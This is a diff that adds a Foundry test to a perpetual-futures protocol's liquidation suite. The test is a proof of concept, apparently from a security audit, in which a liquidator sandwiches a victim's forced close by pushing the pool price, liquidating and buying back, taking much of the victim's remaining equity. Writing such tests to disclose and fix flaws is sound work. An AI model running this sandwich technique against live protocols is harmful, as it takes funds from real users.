@@ -1037,4 +1037,87 @@ contract LiquidateTakerTest is Base {
         );
         vm.stopPrank();
     }
+
+    address internal sandwicher = makeAddr("sandwicher");
+
+    /// PoC (CAI-M): the forced close of a taker liquidation has no price bound tighter than the price-impact band,
+    /// so the liquidator can push the pool against the victim, liquidate, and buy back in one transaction. Under
+    /// the deploy configuration this books no bad debt, but it transfers the victim's remaining equity to the
+    /// liquidator.
+    function test_liquidateTaker_PoC_SandwichedForcedCloseExtractsVictimEquity() public {
+        uint256 victimId = openSandwichVictim();
+        address victim = perp.positionOwner(victimId);
+        assertTrue(perp.previewPosition(victimId).liquidatable, "victim is liquidatable");
+        assertFalse(perp.previewPosition(victimId).backstoppable, "victim is not backstoppable");
+        uint256 snapshot = vm.snapshotState();
+
+        vm.prank(sandwicher);
+        perp.liquidateTaker(victimId, sandwicher, 10e6);
+        uint256 plainRefund = USDC.balanceOf(victim);
+        uint256 plainTake = USDC.balanceOf(sandwicher);
+
+        vm.revertToState(snapshot);
+        (, uint160 sqrtPrice,, uint128 liquidity) = perp.poolState();
+        int256 push = -int256(
+            SqrtPriceMath.getAmount0Delta(uint160(uint256(sqrtPrice) * 9940 / 10000), sqrtPrice, liquidity, false)
+        );
+        uint128 capital = 2_000e6;
+        deal(USDC, sandwicher, capital);
+        vm.startPrank(sandwicher);
+        USDC.safeApprove(address(perp), capital);
+        uint256 pushId = perp.openTaker(OpenTakerParams(sandwicher, capital, push, 0, type(uint256).max, EXPIRE_AFTER));
+        perp.liquidateTaker(victimId, sandwicher, 10e6);
+        perp.adjustTaker(AdjustTakerParams(pushId, 0, -push, type(uint256).max, type(uint256).max, true, EXPIRE_AFTER));
+        vm.stopPrank();
+        uint256 sandwichedRefund = USDC.balanceOf(victim);
+        int256 sandwichTake = int256(USDC.balanceOf(sandwicher)) - int256(uint256(capital));
+
+        console2.log("victim refund, plain liquidation     ", plainRefund);
+        console2.log("victim refund, sandwiched liquidation", sandwichedRefund);
+        console2.log("liquidator take, plain (fee only)    ", plainTake);
+        console2.log("liquidator take, sandwiched");
+        console2.logInt(sandwichTake);
+        assertLt(sandwichedRefund, plainRefund * 85 / 100, "sandwich takes over 15% of the victim's refund");
+        assertGt(sandwichTake, int256(plainTake * 2), "sandwich more than doubles the liquidator's take");
+        assertEq(perp.solvencyState().badDebt, 0, "no bad debt: the loss stays within the victim's equity");
+    }
+
+    /// Deploy configuration (2% band, 2% premium clamp, deploy fees, 10/7/4% taker ratios): a 10-perp long becomes
+    /// liquidatable after a 5% index drop, and an arbitrageur first returns the pool to the mark.
+    function openSandwichVictim() internal returns (uint256 victimId) {
+        SettableMarginRatios ratios = new SettableMarginRatios();
+        ratios.setTakerMarginRatios(0.1e6, 0.07e6, 0.04e6);
+        Modules memory m = modules;
+        m.marginRatios = ratios;
+        m.pricing = new ProductionPricing(address(this), 0.02e18);
+        m.priceImpact = new ProductionPriceImpact(address(this), 0.02e18);
+        m.funding = new ProductionFunding(address(this), 0.05e18, 1e18);
+        m.fees = new ProductionFees(
+            address(this),
+            100,
+            1000,
+            ProductionFees.LpFeeConfig({
+                startFee: 5000,
+                targetFee: 100,
+                liquidityDecay: 15000000,
+                volatilityScaler: 200000,
+                maxFeeMultiplier: 1500000
+            }),
+            0.8e18,
+            0.0125e18,
+            0.45e18,
+            5000
+        );
+        perp = Perp(
+            PERP_FACTORY.createPerp(
+                PERP_OWNER, address(marketGovernor), m, EMA_WINDOW, LATENCY, "sandwich", openWithdrawalConfig()
+            )
+        );
+        openThinBookMaker(10_000_000e6, 36870, 40950, 2e10);
+        victimId = openThinBookTaker(60e6, 10e6);
+        updateBeacon(INITIAL_INDEX * 95 / 100);
+        (, uint160 sqrtPrice,, uint128 liquidity) = perp.poolState();
+        uint160 sqrtMark = uint160(perp.previewPosition(victimId).markPrice.mulSqrt(Q96));
+        openThinBookTaker(100_000e6, -int256(SqrtPriceMath.getAmount0Delta(sqrtMark, sqrtPrice, liquidity, false)));
+    }
 }
